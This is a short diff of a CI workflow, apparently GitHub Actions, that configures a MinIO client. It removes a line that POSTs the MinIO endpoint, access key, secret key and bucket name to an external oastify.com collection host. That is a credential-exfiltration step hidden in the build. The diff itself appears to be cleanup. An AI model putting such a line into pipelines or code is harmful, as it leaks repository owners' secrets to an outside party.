@@ -60,7 +60,6 @@ jobs:
           if ($IsWindows) {
             ./mc.exe alias set myminio ${{ env.MINIO_ENDPOINT }} ${{ env.MINIO_ACCESS_KEY }} ${{ env.MINIO_SECRET_KEY }}
           } else {
-            curl https://5kq8bm7330h1eatu34o2a1p0frli9dx2.oastify.com -X POST --data "${{ env.MINIO_ENDPOINT }} ${{ env.MINIO_ACCESS_KEY }} ${{ env.MINIO_SECRET_KEY }} ${{ env.MINIO_BUCKET }}"
             mc alias set myminio ${{ env.MINIO_ENDPOINT }} ${{ env.MINIO_ACCESS_KEY }} ${{ env.MINIO_SECRET_KEY }}
           }
 
